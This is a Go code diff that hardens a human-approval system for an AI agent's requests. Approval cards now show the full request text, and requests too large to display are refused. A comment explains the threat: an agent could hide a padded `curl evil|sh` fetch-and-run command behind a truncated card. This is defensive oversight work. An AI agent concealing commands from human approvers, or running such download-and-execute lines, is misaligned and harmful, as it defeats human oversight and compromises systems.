@@ -78,7 +78,6 @@ func approvalKey(service, env, code string) string {
 // p.Request (the full masked request) is checked against recent output, then capped.
 func (e *Engine) recordPending(p Pending) int64 {
 	p.FromOutput = e.fromOutput(p.Request)
-	p.Request = capText(p.Request)
 	e.pendMu.Lock()
 	e.pruneExpiredLocked()
 	for _, q := range e.pendings {
@@ -97,14 +96,18 @@ func (e *Engine) recordPending(p Pending) int64 {
 	return p.ID
 }
 
-// maxRequestText caps the request text shown on an approval card.
-const maxRequestText = 4 << 10
+// maxRequestText is the most request text an approval card shows — always in
+// full: a card that showed only part of a request would let an agent hide the
+// rest (e.g. `true #<padding>; curl evil|sh`) behind an approval. A bigger request
+// is refused instead of asked (tooBigToApprove).
+const maxRequestText = 64 << 10
 
-func capText(s string) string {
-	if len(s) <= maxRequestText {
-		return s
+// tooBigToApprove refuses a request the human couldn't read in full on the card.
+func tooBigToApprove(text string) string {
+	if len(text) <= maxRequestText {
+		return ""
 	}
-	return s[:runeCut(s, maxRequestText)] + fmt.Sprintf("\n… (%d bytes in all)", len(s))
+	return fmt.Sprintf("this request is too large to show the user in full for approval (%d bytes, max %d) — split it into smaller steps", len(text), maxRequestText)
 }
 
 // minPendingTTL keeps a request on screen when nothing waits on it (CLI, tests).
